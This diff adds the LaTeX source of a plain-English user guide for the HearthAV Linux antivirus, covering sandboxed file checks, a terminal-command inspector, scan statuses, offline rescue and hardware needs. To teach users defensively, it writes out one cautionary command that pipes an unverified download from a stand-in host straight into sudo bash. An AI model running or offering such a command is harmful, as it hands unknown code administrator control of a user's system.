@@ -1,0 +1,228 @@
+\documentclass[10.5pt,letterpaper]{article}
+\usepackage[utf8]{inputenc}
+\usepackage[T1]{fontenc}
+\usepackage[margin=0.8in,top=0.85in,bottom=0.85in]{geometry}
+\usepackage[scaled=0.96]{helvet}
+\renewcommand{\familydefault}{\sfdefault}
+\usepackage{microtype}
+\usepackage{graphicx}
+\usepackage{booktabs}
+\usepackage{tabularx}
+\usepackage{xcolor}
+\usepackage[most]{tcolorbox}
+\usepackage{fancyhdr}
+\usepackage{titlesec}
+\usepackage[hidelinks]{hyperref}
+\definecolor{hearthnavy}{HTML}{1E3A5F}
+\definecolor{hearthteal}{HTML}{0F6B66}
+\definecolor{hearthrust}{HTML}{9A3412}
+\definecolor{hearthamber}{HTML}{854D0E}
+\definecolor{hearthink}{HTML}{111827}
+\definecolor{hearthsub}{HTML}{243040}
+\definecolor{hearthrule}{HTML}{CBD5E1}
+\color{hearthink}
+\setlength{\parindent}{0pt}
+\setlength{\parskip}{6pt}
+\titleformat{\section}{\Large\bfseries\color{hearthnavy}}{\thesection.}{0.6em}{}[\titlerule]
+\titleformat{\subsection}{\large\bfseries\color{hearthink}}{}{0pt}{}
+\pagestyle{fancy}
+\fancyhf{}
+\fancyhead[L]{\small\color{hearthsub}HearthAV End-User Whitepaper}
+\fancyhead[R]{\small\color{hearthsub}Plain-English Linux Protection Guide}
+\fancyfoot[C]{\small\color{hearthsub}Page \thepage}
+\renewcommand{\headrulewidth}{0.4pt}
+\begin{document}
+\thispagestyle{empty}
+\begin{tcolorbox}[colback=white,colframe=hearthnavy,boxrule=0pt,leftrule=4pt,arc=0pt,left=12pt,right=10pt,top=8pt,bottom=8pt]
+{\small\bfseries\color{hearthnavy}HEARTHAV END-USER GUIDE \textperiodcentered{} PLAIN-ENGLISH EDITION}\\[6pt]
+{\huge\bfseries\color{hearthnavy} HearthAV: A Plain-English Guide to Everyday Linux Protection}\\[8pt]
+{\normalsize\color{hearthsub} How local shields, isolated file checks, and offline rescue keep your computer safer in the era of AI-assisted scams, without uploading your files or draining your battery.}\\[10pt]
+{\footnotesize\bfseries\color{hearthink} Desktop 4.1.0\textasciitilde{}rc2\textasciitilde{}dev6.4.5  ·  Unified Core 0.2.0 \quad|\quad Free \& Open Source (GPL-2.0-only) \quad|\quad December 2026}\\[2pt]
+{\footnotesize\color{hearthsub} Authoritative companion to the HearthAV Expert Technical Whitepaper (commit fbbe3381)}
+\end{tcolorbox}
+\vspace{6pt}
+\begin{tcolorbox}[colback=white,colframe=hearthteal,boxrule=0.6pt,leftrule=3.5pt,arc=2pt,title={\small\bfseries HONEST SCOPE \& PRE-RELEASE STATUS},coltitle=hearthteal,colbacktitle=white,attach title to upper={\\}]
+\textbf{Read this first: what HearthAV has tested, and what it has not yet tested}\\[4pt]
+HearthAV is pre-release software (version 4.1.0\textasciitilde{}rc2\textasciitilde{}dev6.4.5). Everything described in this guide reflects live code verified through maintainer-led lab tests and isolated virtual machines. No independent outside security firm has audited the project yet, and no multi-week physical laptop battery study has been published.
+
+Every number in this guide states where it comes from: code-enforced limits, virtual-machine tests, or estimated ranges. Whenever a check skips a file or leaves part of a scan unfinished, HearthAV says so plainly instead of printing a reassuring green check mark.
+
+\end{tcolorbox}
+\section{Why Linux Needs Practical Protection Today}
+Two moments happen every week on an ordinary Linux laptop. First, an email arrives with a PDF invoice attached, and you double-click it to pay a bill. Second, your printer stops working, so you search online and copy a one-line terminal command that promises a quick fix.
+
+Most days, both moments are harmless. Yet look closely at how modern scams abuse the exact same habits. An invoice named \texttt{Invoice\_Q4.pdf.sh} can hide a runnable script behind a familiar document label. A helpful-looking support post can hide a command that quietly downloads an unverified program and asks for your administrator password. You do not have to be careless to run into either trick.
+
+\textbf{And} millions of people pick Linux because it runs fast, respects privacy, and avoids constant pop-ups. \textbf{But} low-cost AI tools now let scammers rewrite harmful scripts and disguised attachments in seconds, changing each file's fingerprint faster than classic bad-file lists can keep up. \textbf{Therefore}, HearthAV combines readable local rules, isolated inspection workers, and an offline rescue drive so you stay protected without giving up speed or privacy.
+
+\begin{tcolorbox}[breakable=false,colback=white,colframe=hearthrust,boxrule=0.6pt,leftrule=3.5pt,arc=2pt,left=10pt,right=10pt,top=7pt,bottom=7pt]
+{\footnotesize\bfseries\color{hearthrust}MYTH VS. REALITY  ·  1 OF 3}\\[2pt]
+\textbf{Common belief: "Linux does not need an antivirus; only Windows gets viruses."}\\[4pt]
+That belief made more sense twenty years ago, when home users ran fewer browsers, extensions, and copied terminal fixes. In contrast, modern attackers care far more about what sits inside your account than which desktop icon you click. Your browser holds saved passwords and banking sessions. Developers keep server keys in \texttt{\textasciitilde{}/.ssh} and cloud login tokens in plain folders. One disguised script, compromised package, or rigged terminal paste can steal all of them on Linux just as easily as on Windows. Linux cuts down certain automated worms, yet it cannot block a trap that you accidentally run inside your own account.
+\end{tcolorbox}
+Traditional antivirus tools relied heavily on a single trick: checking whether a file's unique digital ID matched a published list of known malware. When scammers hand-built a few viruses a week, that list worked well. Today, a scammer can change one harmless line inside a script and produce a brand-new digital ID in less than a second. Figure 1 shows why checking what is inside a file beats relying on a fixed list alone.
+
+\begin{figure}[htbp]\centering
+\includegraphics[width=0.98\linewidth]{user_figures/ufig1_why_signatures_miss.pdf}
+\caption{Figure 1. Classic fingerprint lists miss brand-new disguised files because one minor edit creates a brand-new ID. HearthAV opens suspicious files inside a locked worker to inspect their true file type, hidden script markers, and behavior clues before you open them.}
+\end{figure}
+Notice the practical payoff in Figure 1. HearthAV still uses the standard ClamAV signature database when you want known-bad matching, because fixed lists remain fast and accurate for older threats. Around that list, HearthAV adds structural checks that spot mismatches between a file's name and its real contents, hidden embedded code, and suspicious download behavior. If a file hides a script behind a PDF name, changing a single letter inside it no longer hides what the file actually is.
+
+\section{Opening Untrusted Files Inside a Locked Glass Booth}
+Here is an odd problem that antivirus makers rarely explain: reading a broken or rigged file can itself be dangerous. Archives, PDFs, photos, and installer scripts use complicated formats. If a security scanner reads those formats with full administrator keys, a clever attacker can sometimes crash the scanner or turn the scanner itself into a doorway into your computer.
+
+To prevent that, HearthAV separates watching from inspecting. Your desktop window runs as your ordinary user account and never unpacks untrusted downloads itself. Whenever a file needs a deep look, HearthAV hands a read-only handle for that one file into a disposable worker built like a locked glass booth. The worker can stare closely at the item, take notes, and pass a short plain-English verdict back through a slot. It cannot browse your Documents folder, reach the internet, run newly written code, or borrow more memory than its hard ceiling allows.
+
+\begin{figure}[htbp]\centering
+\includegraphics[width=0.98\linewidth]{user_figures/ufig2_glass_booth_isolation.pdf}
+\caption{Figure 2. Each step down the HearthAV stack gives up power so untrusted files are only ever unpacked inside a locked worker with no network access and no ability to browse your personal folders.}
+\end{figure}
+\begin{tcolorbox}[breakable=false,colback=white,colframe=hearthamber,boxrule=0.6pt,leftrule=3.5pt,arc=2pt,left=10pt,right=10pt,top=7pt,bottom=7pt]
+{\footnotesize\bfseries\color{hearthamber}WHERE THIS COMPARISON STOPS}\\[2pt]
+\textbf{What the locked glass booth guards, and where it stops working}\\[4pt]
+A glass booth matches how HearthAV limits damage from a hostile attachment, photo, archive, or copied script on a healthy Linux system. Even if a file breaks the inspection tool inside the booth, your browser logins, photos, and server keys sit outside its reach. This comparison stops working if someone altered your computer's firmware or operating system before HearthAV ever booted. A room cannot lock out a threat that controls the building's foundation. For that rarer case, Section 5 explains how HearthRescue checks your drive from outside it.
+\end{tcolorbox}
+When you open the HearthAV Security Center, you see the result of that design without needing to read raw system logs. Figure 3 shows the live Overview window in the refreshed Luna XP theme from version 4.1.0\textasciitilde{}rc2\textasciitilde{}dev6.4.5. Six status tiles tell you at a glance whether file watching, terminal command checks, network guardrails, the threat list date, history integrity, and offline recovery are ready.
+
+\begin{figure}[htbp]\centering
+\fboxsep=0pt\fboxrule=0.6pt\color{hearthrule}\fbox{\color{hearthink}\includegraphics[width=0.96\linewidth]{user_screenshots/user_ss1_overview.png}}
+\caption{Figure 3. Live Overview window (refreshed Luna XP theme, captured directly from current HearthAV desktop code). Six plain-English status tiles summarize active protection without clutter, and the right column puts Quick scan, single-file scan, folder scan, and Offline scan one click away.}
+\end{figure}
+HearthAV also avoids hair-trigger deletions. Automatic quarantine moves a file out of harm's way only when independent checks agree, and it never deletes your data behind your back. On the Activity page shown in Figure 4, every flagged item explains in everyday language why it paused, offers a safe \textbf{Export} for sharing with IT support, and keeps a \textbf{Restore} button ready if a work file ever gets quarantined by mistake.
+
+\begin{figure}[htbp]\centering
+\fboxsep=0pt\fboxrule=0.6pt\color{hearthrule}\fbox{\color{hearthink}\includegraphics[width=0.96\linewidth]{user_screenshots/user_ss2_activity.png}}
+\caption{Figure 4. Live Activity page populated with realistic local examples: a disguised PDF script held safely in quarantine, a password-protected zip honestly marked Not checked, and a flagged terminal command. Bottom controls let you investigate, run a deeper file check, export, mark safe, or restore.}
+\end{figure}
+\section{Five Local Shields Working Together}
+Single checks have blind spots. A file scanner cannot read a terminal command sitting in your clipboard. A clipboard checker cannot see a program hiding inside live memory. HearthAV fixes that by running five focused local shields that pass short, structured clues to each other right on your own computer.
+
+\begin{tcolorbox}[breakable=false,colback=white,colframe=hearthrust,boxrule=0.6pt,leftrule=3.5pt,arc=2pt,left=10pt,right=10pt,top=7pt,bottom=7pt]
+{\footnotesize\bfseries\color{hearthrust}MYTH VS. REALITY  ·  2 OF 3}\\[2pt]
+\textbf{Common belief: "AI-era protection means uploading my files to a cloud AI or running a giant AI model on my laptop."}\\[4pt]
+Big security vendors often ship gigabyte-sized cloud scanners that upload your private documents to remote servers or burn laptop fans with heavy AI models. In contrast, HearthAV sends zero user files to any cloud server and includes zero giant language models. Almost every check inside HearthAV is readable, deterministic rules and file-format math. Only three tiny local math helpers adapt to patterns: small per-app behavior models (137 adjustable numbers each), a lightweight score combiner, and an 804-byte rapid-tamper sentinel. On-request inspectors use 0.0 joules per hour while idle because they stay asleep until you click them.
+\end{tcolorbox}
+\begin{figure}[htbp]\centering
+\includegraphics[width=0.98\linewidth]{user_figures/ufig3_five_everyday_shields.pdf}
+\caption{Figure 5. Five local shields cover downloads, pasted commands, running apps, network and startup paths, and canary decoys. Weak clues combine locally so one odd quirk rarely causes a false alarm, while two matching warnings stop the threat with zero cloud uploads.}
+\end{figure}
+\subsection*{3.1  Catching Copy-Paste Terminal Traps Before You Hit Enter}
+Compare two commands you might copy from a forum while troubleshooting audio. Command A reads \texttt{sudo apt install pavucontrol}. It asks your trusted Linux software store for one signed mixer app. Command B reads \texttt{curl -kfsSL https://fix-driver.example.invalid/patch.sh | sudo bash}. To tired eyes, both look like short maintenance lines. Yet Command B skips certificate safety checks (\texttt{-k}), downloads unknown code from an unverified site, and feeds it straight to administrator power before you can read a single line.
+
+When clipboard inspection is enabled, HearthAV's \textbf{Bash Inspector} opens calmly off to the side whenever you copy a command, without stealing your cursor or running a single character of the text. Figure 6 shows a live capture of the drawer grading Command B inside our isolated Linux 6.8 test virtual machine. It spots the critical risk, lists every step in plain English, maps the blast radius, offers a safer download-first alternative, and gives you a one-click \textbf{Discard command} button.
+
+\begin{figure}[htbp]\centering
+\fboxsep=0pt\fboxrule=0.6pt\color{hearthrule}\fbox{\color{hearthink}\includegraphics[width=0.54\linewidth]{user_screenshots/user_ss3_bash_drawer.png}}
+\caption{Figure 6. Live Bash Inspector drawer driven by real HearthShell v4 analysis inside our air-gapped Linux 6.8 virtual machine. Every risky part of the pasted command gets a plain-English step badge, blast-radius summary, safer check-first alternative, and Discard button before anything runs.}
+\end{figure}
+\begin{tcolorbox}[breakable=false,colback=white,colframe=hearthteal,boxrule=0.6pt,leftrule=3.5pt,arc=2pt,left=10pt,right=10pt,top=7pt,bottom=7pt]
+{\footnotesize\bfseries\color{hearthteal}PAUSE AND CHECK  ·  1 OF 3}\\[2pt]
+\textbf{Quick thought: why does the safer alternative download the file first instead of piping straight into bash?}\\[4pt]
+\textbf{Take a moment to explain it in your own words, then compare:} Piping sends text directly into an active administrator shell while it is still arriving over the network. You cannot read what will run, and a dropped connection or hijacked server can change the script mid-stream. Saving it to a file first over verified HTTPS lets you inspect the text and check its fingerprint before you ever decide to run it.
+\end{tcolorbox}
+\subsection*{3.2  Seeing What Is Actually Running Without Guessing}
+Standard task managers show cryptic names like \texttt{kworker/u16:2} or \texttt{python3} without telling you whether a program belongs there. HearthAV's \textbf{Processes} tab stays completely asleep until you click \textbf{Inspect processes} (0.0 joules per hour while idle). When you run it, Pass 1 builds the readable family tree in roughly 40 to 100 milliseconds, and Pass 2 checks unique executable files and live memory.
+
+Figure 7 captures the live Processes page displaying real data collected inside our Linux 6.8 virtual machine (77 guest processes scanned in 43 milliseconds for the tree and 188 milliseconds for deep checks). Notice the selected row for \texttt{python3} (PID 132). Instead of flashing a vague red icon, HearthAV spells out a plain-English sentence: \emph{"Flagged instead of routine because: Live memory checks found altered or injected code that does not match the app. Normal system tasks do not do this."} Every process card also records exactly what was checked and what could not be read due to permissions.
+
+\begin{figure}[htbp]\centering
+\fboxsep=0pt\fboxrule=0.6pt\color{hearthrule}\fbox{\color{hearthink}\includegraphics[width=0.96\linewidth]{user_screenshots/user_ss4_processes.png}}
+\caption{Figure 7. Live Processes view (refreshed Luna XP theme) populated with a real snapshot of 77 processes from our air-gapped Linux 6.8 virtual machine. HearthProc v1 finishes the tree in 43 ms, highlights PID 132 with a clear contrast reason, and stays at 0.0 J/hr when you are not scanning.}
+\end{figure}
+\subsection*{3.3  Quiet Guardrails, Decoy Files, and Safer Recovery}
+Behind those interactive views, three quiet shields help prevent sudden damage while you work. \textbf{HearthWall} watches program launches and blocks risky shortcuts at the operating-system level when your Linux kernel supports it (Linux 6.8 or newer recommended). \textbf{HearthGate} guards key download paths before files execute. \textbf{HearthImmune} keeps harmless decoy canary files tucked alongside monitored folders and uses a tiny 804-byte sentinel to spot rapid, ransomware-style file edits so HearthAV can pause the culprit and help restore touched items quickly.
+
+If you experiment with coding assistants or untrusted project scripts, HearthAV's optional isolated workspace zones hide sensitive folders such as \texttt{\textasciitilde{}/.ssh} and cloud credentials from that tool while restricting outbound addresses to domains you allow. That way, a helpful developer helper can still build your app without reading your personal keys.
+
+\section{What "0 Threats Found" Really Means}
+Most antivirus apps train users to chase one comforting green message: \emph{"Scan complete. 0 threats found."} Yet imagine checking a suitcase with an airport baggage X-ray and finding a locked steel box inside that the X-ray beam cannot pierce. Calling the whole suitcase "completely clean" would mislead the traveler. The honest answer is: nothing suspicious appeared in the items the beam could actually read, and one locked box was not checked.
+
+\begin{tcolorbox}[breakable=false,colback=white,colframe=hearthrust,boxrule=0.6pt,leftrule=3.5pt,arc=2pt,left=10pt,right=10pt,top=7pt,bottom=7pt]
+{\footnotesize\bfseries\color{hearthrust}MYTH VS. REALITY  ·  3 OF 3}\\[2pt]
+\textbf{Common belief: "If a scan says 0 threats found, my computer is guaranteed 100\% clean."}\\[4pt]
+No scanner on earth can prove a negative across every encrypted file, brand-new attack, or human scam. In contrast, HearthAV refuses to hide unreadable items behind a green badge. Password-protected archives, damaged downloads, oversized files, and folders blocked by permissions are labeled \textbf{Not checked} or \textbf{Incomplete} instead of clean. You always know the difference between "inspected and found nothing" and "could not open."
+\end{tcolorbox}
+\begin{tcolorbox}[breakable=false,colback=white,colframe=hearthamber,boxrule=0.6pt,leftrule=3.5pt,arc=2pt,left=10pt,right=10pt,top=7pt,bottom=7pt]
+{\footnotesize\bfseries\color{hearthamber}WHERE THIS COMPARISON STOPS}\\[2pt]
+\textbf{What the airport X-ray analogy explains, and where it breaks}\\[4pt]
+Like an airport X-ray, HearthAV inspects items passing through your computer for hidden tools and disguised shapes, and flags opaque locked containers it cannot see inside. This comparison stops working when a scammer bypasses your computer completely: for instance, a convincing phishing email or phone call where you willingly type a bank code into a fake website. No local file scanner can stop a password you type directly into a look-alike form.
+\end{tcolorbox}
+Table 1 translates every status label you will see in Activity and Scan Reports into plain next steps. Keep it handy whenever a scan ends with a yellow tag instead of green.
+
+\begin{table}[htbp]\centering\small
+\textbf{Table 1. Plain-English guide to HearthAV scan statuses and what to do next}\\[5pt]
+\begin{tabular}{>{\raggedright\arraybackslash}p{0.18\linewidth}>{\raggedright\arraybackslash}p{0.41\linewidth}>{\raggedright\arraybackslash}p{0.41\linewidth}}\toprule
+\textbf{Status label} & \textbf{What HearthAV actually found} & \textbf{Practical next step} \\ \midrule
+Clean / Routine & The file or process could be read in full and matched no active warning rules or bad-file lists. & Continue normally. Still treat unexpected emails or login pages with caution. \\
+Not checked / Skipped & A password-protected zip, missing permission, size ceiling, or deleted file prevented full reading. & Do not assume it is safe. Only open encrypted archives from senders you verified separately. \\
+Needs review & One unusual clue appeared (such as an unverified remote paste or odd file layout), without two matching alerts. & Read the plain-English reason first. Use Discard or check the publisher before opening. \\
+Quarantined / High risk & Independent checks agreed that the item looks harmful, or live memory did not match the app on disk. & Leave it quarantined while you verify where it came from. Use Export if IT support asks for details. \\
+Incomplete scan & A scan stopped early, hit a battery or heat pause, or ran into read errors before finishing every folder. & Fix the pause reason (plug in power, let the drive cool, or check permissions) and re-run. \\
+\bottomrule\end{tabular}
+\end{table}
+\begin{tcolorbox}[breakable=false,colback=white,colframe=hearthteal,boxrule=0.6pt,leftrule=3.5pt,arc=2pt,left=10pt,right=10pt,top=7pt,bottom=7pt]
+{\footnotesize\bfseries\color{hearthteal}PAUSE AND CHECK  ·  2 OF 3}\\[2pt]
+\textbf{Quick thought: you download TaxBackup\_2026.zip from an email and HearthAV marks it Not checked. Should you assume it is safe?}\\[4pt]
+\textbf{Take a moment to explain why, then compare:} No. \emph{Not checked} means the scanner hit a password lock it does not have the key for. Call or message the sender through a separate, known channel to confirm they really sent it before entering any password or unpacking it.
+\end{tcolorbox}
+\section{Offline Emergency Cleanup with HearthRescue}
+Imagine trying to check whether a bathroom scale is rigged while standing on that exact scale. If the springs inside are bent, every reading lies in the same direction. Computers have the same blind spot: if sophisticated malware buries itself inside your running Linux operating system before HearthAV wakes up, the operating system itself can hide files or alter answers.
+
+\textbf{HearthRescue} solves that by stepping outside your everyday system. You boot your computer from a spare USB flash drive (1 GB or larger) or use the optional one-time desktop boot option on supported UEFI systems. HearthRescue starts a fresh, read-only Debian Live environment with networking turned off and mounts your main drive strictly read-only so nothing on your disk can run or change while it looks around. Figure 8 compares daily desktop protection with offline rescue.
+
+\begin{figure}[htbp]\centering
+\includegraphics[width=0.98\linewidth]{user_figures/ufig4_online_vs_offline_rescue.pdf}
+\caption{Figure 8. Everyday desktop shields guard daily downloads and commands. When you suspect deep tampering that could blind the running OS, HearthRescue boots a fresh read-only system outside your main drive to inspect files without waking the installed OS.}
+\end{figure}
+Notice the two scan modes built into HearthRescue so older laptops are not forced into heavy memory requirements. \textbf{Quick Forensic} skips loading the big ClamAV signature database entirely (0 scanner workers), keeping its estimated memory floor around \textbf{2 GB}. \textbf{Full Deep} runs quick forensic checks first and loads the ClamAV signature engine only at the final stage (1 isolated worker below 16 GB of RAM, or 2 workers on 16 GB and above), with a \textbf{4 GB minimum} and \textbf{6 to 8 GB recommended}. Rescue runs with swap turned off to avoid leaving sensitive clues on disk, and repository virtual-machine tests passed at 8 GB.
+
+\begin{figure}[htbp]\centering
+\fboxsep=0pt\fboxrule=0.6pt\color{hearthrule}\fbox{\color{hearthink}\includegraphics[width=0.96\linewidth]{user_screenshots/user_ss6_rescue.png}}
+\caption{Figure 9. Live HearthRescue v2 offline kiosk captured under Xvfb. The top bar displays live CPU and drive temperatures alongside power state so long scans can pause cleanly if a laptop runs hot or low on battery. Your drive opens strictly read-only with network access turned off.}
+\end{figure}
+Two practical setup notes prevent surprises on emergency day. First, UEFI computers currently need \textbf{Secure Boot} turned off temporarily while booting the USB rescue stick. Second, the optional one-time desktop staging feature requires Debian-family Linux using UEFI and \texttt{systemd-boot}; on any other bootloader (such as GRUB), simply write \texttt{HearthAV-Rescue-amd64.iso} to a spare USB drive using raw/DD mode.
+
+\begin{tcolorbox}[breakable=false,colback=white,colframe=hearthteal,boxrule=0.6pt,leftrule=3.5pt,arc=2pt,left=10pt,right=10pt,top=7pt,bottom=7pt]
+{\footnotesize\bfseries\color{hearthteal}PAUSE AND CHECK  ·  3 OF 3}\\[2pt]
+\textbf{Quick thought: when is a normal desktop scan enough, and when should you grab your HearthRescue USB drive?}\\[4pt]
+\textbf{Take a moment to decide, then compare:} For one odd download, a suspicious browser tab, or a copied terminal command you discarded before running, a normal desktop Quick scan plus Quarantine handles it cleanly. Reach for your HearthRescue USB drive when core system files keep changing on their own, security alerts vanish mysteriously, your integrity check fails repeatedly, or your computer refuses to trust a normal boot.
+\end{tcolorbox}
+\section{Installing HearthAV and Checking If Your Computer Fits}
+You can install HearthAV either with the graphical setup wizard or with \textbf{LunaTUI}, a guided terminal installer built for headless servers, SSH sessions, and desktops alike. Both installers walk you through the same plain-English shield toggles, test your system's isolation support, and verify downloaded signatures before turning protection on. Figure 10 shows two real frames captured inside our live Linux 6.8 virtual machine: the refreshed Luna XP protection menu on top, and the new completion dialog with optional ways to support free open-source development on the bottom.
+
+\begin{figure}[htbp]\centering
+\fboxsep=0pt\fboxrule=0.6pt\color{hearthrule}\fbox{\color{hearthink}\includegraphics[width=0.88\linewidth]{user_screenshots/user_ss5_lunatui.png}}
+\caption{Figure 10. Real LunaTUI v1 screens rendered inside our air-gapped QEMU/KVM Linux 6.8 virtual machine (TrueColor mode, refreshed Luna XP palette). Top: protection options checklist before installing. Bottom: completion dialog with clickable Ways to give links to support development or donate directly to RAINN.}
+\end{figure}
+Before installing, check Table 2 to pick the mode that matches your computer's memory and storage. HearthAV's own shields stay remarkably light, using roughly \textbf{0.1 to 0.5 GB} of memory. Most of the RAM floor comes from the full ClamAV signature database, which needs roughly \textbf{1.0 to 1.2 GB} per resident scanner worker (plus headroom if two checks overlap).
+
+\begin{table}[htbp]\centering\small
+\textbf{Table 2. Verified hardware, memory, and disk guide by HearthAV mode}\\[5pt]
+\begin{tabular}{>{\raggedright\arraybackslash}p{0.23\linewidth}>{\raggedright\arraybackslash}p{0.21\linewidth}>{\raggedright\arraybackslash}p{0.20\linewidth}>{\raggedright\arraybackslash}p{0.36\linewidth}}\toprule
+\textbf{Mode} & \textbf{Minimum RAM} & \textbf{Recommended RAM} & \textbf{Storage \& Linux requirements} \\ \midrule
+Portable CLI (on-demand only) & 2 GB & 4 GB & \textasciitilde{}250 to 350 MB free disk. Runs without a background service. Linux 5.13+. \\
+Standard Desktop + Unified Core & 4 GB & 8 GB+ & \textasciitilde{}1.2 to 1.5 GB free disk (plus \textasciitilde{}1.0 to 1.2 GB RAM per ClamAV worker). 2+ 64-bit cores. Linux 6.8+ rec. \\
+HearthRescue Quick Forensic & \textasciitilde{}2 GB (code-derived) & 4 GB & >= 1 GB USB drive. 0 ClamAV workers loaded. UEFI, Secure Boot off during rescue. \\
+HearthRescue Full Deep & \textasciitilde{}4 GB & 6 to 8 GB (VM-tested: 8 GB) & >= 1 GB USB drive. 1 worker < 16 GB RAM, 2 workers >= 16 GB. Swap disabled during rescue. \\
+\bottomrule\end{tabular}
+\end{table}
+\begin{figure}[htbp]\centering
+\includegraphics[width=0.98\linewidth]{user_figures/ufig5_memory_and_hardware_guide.pdf}
+\caption{Figure 11. Memory requirements grouped by mode. HearthAV's own shields stay under half a gigabyte; turning on full ClamAV signature scanning sets the 4 GB minimum / 8 GB recommended floor.}
+\end{figure}
+One honest hardware caveat matters for older laptops: while the basic scanner works on Linux 5.13 or newer, full kernel-level program guards (HearthWall and isolated inspection locks) work best on \textbf{Linux 6.8 or newer} on standard 64-bit x86\_64 PCs. If you run an older kernel, the installer clearly lists which optional shield is unavailable and leaves it turned off.
+
+\section{Five Everyday Habits That Multiply Your Protection}
+Software shields handle a huge share of modern digital traps, yet calm daily habits close the gaps that no scanner can ever see inside. Five short practices keep almost every Linux laptop resilient without turning everyday work into a chore:
+
+\begin{itemize}
+\item \textbf{Keep regular Linux updates turned on.} Security updates patch browser and operating-system flaws before scammers can mass-produce exploits.
+\item \textbf{Pause before pasting terminal commands.} Copy unfamiliar commands through Bash Inspector first, and save web scripts to read before running them.
+\item \textbf{Test your HearthRescue USB drive once before an emergency.} Make sure you know which key opens your computer's boot menu so you are not guessing under stress.
+\item \textbf{Read yellow "Not checked" labels seriously.} Treat password-protected attachments and incomplete scans as unverified until you confirm the sender.
+\item \textbf{Keep one offline backup of files you cannot replace.} Photos, tax records, and family documents stored on an unplugged drive survive hardware failure and ransomware alike.
+\end{itemize}
+\subsection*{Where to Go Next}
+If you are a system administrator, developer, or security reviewer who wants the full kernel design, privilege tables, exact equations, source-verified memory measurements, and all 146 technical references behind this guide, open the companion \textbf{HearthAV Expert Technical Whitepaper} (\texttt{expert HearthAV whitepaper.pdf}) at the top of the repository. Every simplified explanation in this user guide maps directly to that audited technical reference and to the live GPL-2.0-only source code.
+
+\end{document}
